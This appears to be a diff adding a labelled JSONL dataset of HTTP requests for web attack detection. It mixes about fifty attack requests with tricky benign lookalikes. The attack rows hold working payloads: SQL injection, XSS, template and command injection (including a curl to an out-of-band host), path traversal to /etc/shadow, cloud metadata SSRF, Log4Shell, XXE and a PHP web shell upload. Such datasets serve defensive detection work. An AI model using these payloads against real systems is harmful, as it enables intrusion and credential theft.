@@ -1,0 +1,120 @@
+{"attack": true, "method": "GET", "path": "/.env", "status": 404}
+{"attack": true, "method": "GET", "path": "/.git/config", "status": 404}
+{"attack": true, "method": "GET", "path": "/.git/HEAD", "status": 200}
+{"attack": true, "method": "GET", "path": "/.aws/credentials", "status": 404}
+{"attack": true, "method": "GET", "path": "/backup.zip", "status": 404}
+{"attack": true, "method": "GET", "path": "/db.sql", "status": 404}
+{"attack": true, "method": "GET", "path": "/wp-config.php.bak", "status": 404}
+{"attack": true, "method": "GET", "path": "/id_rsa", "status": 404}
+{"attack": true, "method": "GET", "path": "/shell.php", "status": 404, "query": "cmd=id"}
+{"attack": true, "method": "GET", "path": "/uploads/shell2.php", "status": 200, "query": "cmd=whoami"}
+{"attack": true, "method": "GET", "path": "/actuator/env", "status": 404}
+{"attack": true, "method": "GET", "path": "/actuator/heapdump", "status": 200}
+{"attack": true, "method": "GET", "path": "/manager/html", "status": 401}
+{"attack": true, "method": "GET", "path": "/solr/admin/info/system", "status": 404}
+{"attack": true, "method": "GET", "path": "/v2/_catalog", "status": 404}
+{"attack": true, "method": "GET", "path": "/.DS_Store", "status": 404}
+{"attack": true, "method": "GET", "path": "/web.config", "status": 404}
+{"attack": true, "method": "GET", "path": "/trace.axd", "status": 404}
+{"attack": true, "method": "GET", "path": "/console/login/LoginForm.jsp", "status": 404}
+{"attack": true, "method": "GET", "path": "/cgi-bin/test.cgi", "status": 404}
+{"attack": true, "method": "GET", "path": "/item", "status": 200, "query": "id=1' OR '1'='1"}
+{"attack": true, "method": "GET", "path": "/item", "status": 500, "query": "id=1 UNION SELECT NULL,NULL--"}
+{"attack": true, "method": "GET", "path": "/item", "status": 200, "query": "id=1 AND SLEEP(5)"}
+{"attack": true, "method": "GET", "path": "/item", "status": 500, "query": "id=1'%20AND%20extractvalue(1,concat(0x7e,version()))--"}
+{"attack": true, "method": "GET", "path": "/search", "status": 200, "query": "q=<script>alert(1)</script>"}
+{"attack": true, "method": "GET", "path": "/search", "status": 200, "query": "q=\"><img src=x onerror=alert(1)>"}
+{"attack": true, "method": "GET", "path": "/render", "status": 200, "query": "name={{7*7}}"}
+{"attack": true, "method": "GET", "path": "/render", "status": 500, "query": "name=${T(java.lang.Runtime).getRuntime().exec('id')}"}
+{"attack": true, "method": "GET", "path": "/ping", "status": 200, "query": "host=127.0.0.1;id"}
+{"attack": true, "method": "GET", "path": "/ping", "status": 200, "query": "host=127.0.0.1|cat /etc/passwd"}
+{"attack": true, "method": "GET", "path": "/ping", "status": 200, "query": "host=$(curl http://x.oast.fun)"}
+{"attack": true, "method": "GET", "path": "/download", "status": 400, "query": "file=../../../../etc/passwd"}
+{"attack": true, "method": "GET", "path": "/download", "status": 400, "query": "file=....//....//etc/shadow"}
+{"attack": true, "method": "GET", "path": "/view", "status": 200, "query": "page=php://filter/convert.base64-encode/resource=index.php"}
+{"attack": true, "method": "GET", "path": "/fetch", "status": 200, "query": "url=http://169.254.169.254/latest/meta-data/iam/security-credentials/"}
+{"attack": true, "method": "GET", "path": "/fetch", "status": 500, "query": "url=file:///etc/passwd"}
+{"attack": true, "method": "GET", "path": "/", "status": 200, "query": "x=${jndi:ldap://a.b.c/x}"}
+{"attack": true, "method": "POST", "path": "/upload", "status": 200, "body": "filename=\"shell1.php\" <?php system($_GET['c']); ?>", "type": "multipart/form-data"}
+{"attack": true, "method": "POST", "path": "/xml", "status": 500, "body": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>", "type": "application/xml"}
+{"attack": true, "method": "POST", "path": "/login", "status": 200, "body": "username=admin'--&password=x", "type": "application/x-www-form-urlencoded"}
+{"attack": true, "method": "POST", "path": "/login", "status": 200, "body": "{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}", "type": "application/json"}
+{"attack": true, "method": "POST", "path": "/graphql", "status": 200, "body": "{\"query\":\"{__schema{types{name fields{name}}}}\"}", "type": "application/json"}
+{"attack": true, "method": "GET", "path": "/static/js/app.js.map", "status": 200}
+{"attack": true, "method": "GET", "path": "/env.js", "status": 404}
+{"attack": true, "method": "GET", "path": "/swagger-ui.html", "status": 404}
+{"attack": true, "method": "GET", "path": "/v3/api-docs", "status": 404}
+{"attack": true, "method": "GET", "path": "/zzz-nonexistent-xyz123", "status": 404}
+{"attack": true, "method": "GET", "path": "/sso/login", "status": 401, "query": "token=eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiJ9."}
+{"attack": true, "method": "GET", "path": "/api/v1/users/1/../2", "status": 404}
+{"attack": true, "method": "GET", "path": "/api/v1/admin/export", "status": 403}
+{"attack": false, "method": "GET", "path": "/admin", "status": 200}
+{"attack": false, "method": "GET", "path": "/admin", "status": 404}
+{"attack": false, "method": "GET", "path": "/admin/users", "status": 200, "query": "page=2"}
+{"attack": false, "method": "GET", "path": "/wp-admin/", "status": 200}
+{"attack": false, "method": "GET", "path": "/wp-login.php", "status": 200}
+{"attack": false, "method": "GET", "path": "/actuator/health", "status": 200}
+{"attack": false, "method": "GET", "path": "/metrics", "status": 200}
+{"attack": false, "method": "GET", "path": "/swagger/index.html", "status": 200}
+{"attack": false, "method": "GET", "path": "/openapi.json", "status": 200}
+{"attack": false, "method": "GET", "path": "/api-docs", "status": 200}
+{"attack": false, "method": "GET", "path": "/static/js/main.3f2a1c.js", "status": 200}
+{"attack": false, "method": "GET", "path": "/static/js/main.3f2a1c.js.map", "status": 200}
+{"attack": false, "method": "GET", "path": "/config.json", "status": 200}
+{"attack": false, "method": "GET", "path": "/env.js", "status": 200}
+{"attack": false, "method": "GET", "path": "/assets/config.json", "status": 200}
+{"attack": false, "method": "GET", "path": "/favicon.ico", "status": 404}
+{"attack": false, "method": "GET", "path": "/robots.txt", "status": 200}
+{"attack": false, "method": "GET", "path": "/.well-known/openid-configuration", "status": 200}
+{"attack": false, "method": "GET", "path": "/.well-known/security.txt", "status": 404}
+{"attack": false, "method": "GET", "path": "/apple-touch-icon.png", "status": 404}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=O'Reilly+books"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=select+shoes+from+italy"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=how+to+drop+a+table+in+postgres"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=c%2B%2B+script+tag"}
+{"attack": false, "method": "GET", "path": "/product/42", "status": 200, "query": "utm_source=google&utm_medium=cpc&gclid=EAIaIQobChMI"}
+{"attack": false, "method": "GET", "path": "/oauth/callback", "status": 302, "query": "code=4/0AX4XfWh8s&state=xyzABC123"}
+{"attack": false, "method": "GET", "path": "/login", "status": 200, "query": "next=/dashboard"}
+{"attack": false, "method": "POST", "path": "/login", "status": 200, "body": "username=alice&password=hunter2", "type": "application/x-www-form-urlencoded"}
+{"attack": false, "method": "POST", "path": "/login", "status": 401, "body": "username=alice&password=wrong", "type": "application/x-www-form-urlencoded"}
+{"attack": false, "method": "POST", "path": "/api/v1/orders", "status": 201, "body": "{\"sku\":\"A-1\",\"qty\":2,\"note\":\"leave at door\"}", "type": "application/json"}
+{"attack": false, "method": "POST", "path": "/graphql", "status": 200, "body": "{\"query\":\"query Cart($id: ID!){cart(id:$id){items{sku qty}}}\",\"variables\":{\"id\":\"42\"}}", "type": "application/json"}
+{"attack": false, "method": "POST", "path": "/comments", "status": 201, "body": "{\"body\":\"Use SELECT * FROM users WHERE id = 1 to check; then run it again\"}", "type": "application/json"}
+{"attack": false, "method": "POST", "path": "/comments", "status": 201, "body": "{\"body\":\"The <script> tag should go at the end of body\"}", "type": "application/json"}
+{"attack": false, "method": "GET", "path": "/api/v1/users/7f3c1c9e-8a55-4b0a-9f1e-2f5b1a0d9c11", "status": 200}
+{"attack": false, "method": "GET", "path": "/files/report-2026.pdf", "status": 200}
+{"attack": false, "method": "GET", "path": "/download", "status": 200, "query": "file=report-2026.pdf"}
+{"attack": false, "method": "GET", "path": "/redirect", "status": 302, "query": "url=https://example.com/pricing"}
+{"attack": false, "method": "GET", "path": "/export", "status": 200, "query": "format=csv&from=2026-01-01&to=2026-02-01"}
+{"attack": false, "method": "PUT", "path": "/api/v1/profile", "status": 200, "body": "{\"name\":\"Zoë\",\"bio\":\"I like cats; id love to chat\"}", "type": "application/json"}
+{"attack": false, "method": "DELETE", "path": "/api/v1/sessions/current", "status": 204}
+{"attack": false, "method": "GET", "path": "/health", "status": 200}
+{"attack": false, "method": "GET", "path": "/backup", "status": 404}
+{"attack": false, "method": "GET", "path": "/test", "status": 404}
+{"attack": false, "method": "GET", "path": "/debug", "status": 404}
+{"attack": false, "method": "GET", "path": "/console", "status": 200}
+{"attack": false, "method": "GET", "path": "/phpinfo.php", "status": 404}
+{"attack": false, "method": "GET", "path": "/server-status", "status": 403}
+{"attack": false, "method": "GET", "path": "/api/v1/config", "status": 200}
+{"attack": false, "method": "GET", "path": "/login.php", "status": 404}
+{"attack": false, "method": "GET", "path": "/index.php", "status": 200, "query": "id=1"}
+{"attack": false, "method": "GET", "path": "/blog/2026/12/how-we-scaled-postgres", "status": 200}
+{"attack": false, "method": "GET", "path": "/category/shoes", "status": 200, "query": "sort=price_asc&size=42&color=black&page=3"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=c%27est+la+vie"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=rock+%26+roll"}
+{"attack": false, "method": "GET", "path": "/search", "status": 200, "query": "q=100%25+cotton+and+silk"}
+{"attack": false, "method": "GET", "path": "/api/v1/feed", "status": 200, "query": "cursor=eyJpZCI6MTIzNDU2fQ%3D%3D&limit=20"}
+{"attack": false, "method": "GET", "path": "/i/abcdef/image.webp", "status": 200, "query": "w=640&q=75"}
+{"attack": false, "method": "GET", "path": "/landing", "status": 200, "query": "utm_source=newsletter&utm_medium=email&utm_campaign=winter_2026&mc_cid=abc123"}
+{"attack": false, "method": "GET", "path": "/landing", "status": 200, "query": "fbclid=IwAR0abcdEFGHijklMNOP_1234567890"}
+{"attack": false, "method": "GET", "path": "/api/v2/geo", "status": 200, "query": "lat=52.5200&lon=13.4050&radius=10km"}
+{"attack": false, "method": "POST", "path": "/api/v1/events", "status": 202, "body": "{\"event\":\"click\",\"ts\":1766600000,\"props\":{\"id\":\"btn-42\",\"x\":12,\"y\":99}}", "type": "application/json"}
+{"attack": false, "method": "POST", "path": "/checkout", "status": 200, "body": "name=Sean+O%27Brien&address=12+Main+St.&zip=02139", "type": "application/x-www-form-urlencoded"}
+{"attack": false, "method": "POST", "path": "/contact", "status": 200, "body": "message=Hi%2C+my+order+is+late.+Can+you+check+and+update+me%3F+Thanks", "type": "application/x-www-form-urlencoded"}
+{"attack": false, "method": "POST", "path": "/api/v1/messages", "status": 201, "body": "{\"text\":\"lol ok; see you at 5 -- bring snacks & drinks\"}", "type": "application/json"}
+{"attack": false, "method": "GET", "path": "/docs/sql/select-from-where", "status": 200}
+{"attack": false, "method": "GET", "path": "/reset-password", "status": 200, "query": "token=3f1b2c4d5e6f"}
+{"attack": false, "method": "GET", "path": "/u/zoë/photos", "status": 200}
+{"attack": false, "method": "PATCH", "path": "/api/v1/items/9", "status": 200, "body": "{\"price\":12.5,\"tags\":[\"new\",\"sale\"]}", "type": "application/json"}
+{"attack": false, "method": "GET", "path": "/ws", "status": 101}
+{"attack": false, "method": "GET", "path": "/sitemap.xml", "status": 200}
